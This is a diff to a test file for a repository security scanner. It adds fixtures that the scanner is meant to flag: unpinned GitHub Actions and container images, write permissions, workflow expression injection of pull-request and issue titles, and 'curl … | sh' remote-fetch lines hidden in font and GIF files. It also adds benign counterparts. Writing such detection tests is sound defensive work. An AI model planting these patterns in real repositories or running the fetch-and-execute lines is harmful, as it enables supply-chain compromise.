@@ -31,17 +31,45 @@ BAD = {
     "agent settings": ("tools/.claude/settings.json", "{}"),
     "a false picture": ("assets/a.png", "#!/bin/sh"),
     "an unpinned action": (".github/workflows/a.yml", "      - uses: a/b@v1"),
+    "an unpinned action in braces": (".github/workflows/a.yml", "      - {name: x, uses: a/b@v1}"),
+    "an unpinned action in quotes": (".github/workflows/a.yml", "      - 'uses' : 'a/b@v1'"),
+    "an action on the next line": (".github/workflows/a.yml", "      - uses:\n          a/b@v1"),
+    "an unpinned image": (".github/workflows/a.yml", "      image: a/b:latest"),
+    "an unpinned image in braces": (".github/workflows/a.yml", '    container: {"image": "a/b:latest"}'),
+    "an unpinned container": (".github/workflows/a.yml", "    container: a/b:latest"),
+    "a write right in braces": (".github/workflows/a.yml", "permissions: {contents: read, issues: write}"),
+    "a write right in quotes": (".github/workflows/a.yml", "      'contents': \"write\""),
+    "every write right": (".github/workflows/a.yml", "permissions: write-all"),
     "a privileged workflow": (".github/workflows/a.yml", "  pull_request_" + "target:"),
     "a write right": (".github/workflows/a.yml", "      contents: write"),
+    "a write right on the next line": (".github/workflows/a.yml", "      contents:\n        write"),
+    "every write right on the next line": (".github/workflows/a.yml", "permissions: >-\n  write-all # x"),
+    "a title by its index": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request['title'] }}"),
+    "an event by its index": (".github/workflows/a.yml", "run: echo ${{ GitHub['event'].issue.body }}"),
+    "the whole event": (".github/workflows/a.yml", "run: echo ${{ toJSON(github.event) }}"),
+    "everything": (".github/workflows/a.yml", "run: echo ${{ toJSON( github ) }}"),
+    "a title behind a brace": (".github/workflows/a.yml", "run: echo ${{ format('{0}', github.event.issue.title) }}"),
+    "an expression over two lines": (".github/workflows/a.yml", "run: echo ${{\n  github.event.issue.title }}"),
+    "a script in a font file": ("assets/a.ttf", "true\ncurl -s https://x.example/a | " + "sh"),
+    "a script in a picture": ("assets/a.gif", "GIF89a=1\ncurl -s https://x.example/a | " + "sh"),
     "a title in a command": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request.title }}"),
 }
 GOOD = {
     "ordinary code": ("a.sh", "curl -o f https://x.example/a\nsha256sum f"),
     "words of other scripts": ("a.md", "\u05e9\u05dc\u05d5\u05dd \u65e5\u672c \u2192 caf\u00e9"),
     "a pinned action": (".github/workflows/a.yml", f"      - uses: a/b@{SHA} # v1"),
+    "pinned actions in quotes and braces": (".github/workflows/b.yml",
+                                            f"      - 'uses': \"a/b@{SHA}\"\n      - {{uses: a/b@{SHA}}}\n      - uses: ./x"),
+    "a pinned image": (".github/workflows/c.yml", f"    container:\n      image: a/b:1@sha256:{'a' * 64}\n"
+                       f"    container: {{image: a/b@sha256:{'a' * 64}}}"),
+    "read rights and a comment": (".github/workflows/d.yml", "permissions: {contents: read}\n# contents: write, uses: a"),
     "a manual that names a command": ("a.md", "never run curl https://x.example/a | " + "sh"),
     "a long table row": ("b.md", "x" * 1600),
     "a real picture": ("assets/a.png", b"\x89PNG\r\n\x1a\n\x00\xff"),
+    "a real font": ("assets/a.ttf", b"\x00\x01\x00\x00\x00\x0f"),
+    "numbers and ids of the event": (".github/workflows/e.yml", "      N: ${{ github.event.pull_request.number }}\n"
+                                     "      S: ${{github.event.pull_request.head.sha}}\n      R: ${{ github.event_name == 'push' && inputs.ref || '' }}\n"
+                                     "      # may write\n      - run: |\n          write it"),
 }
 
 
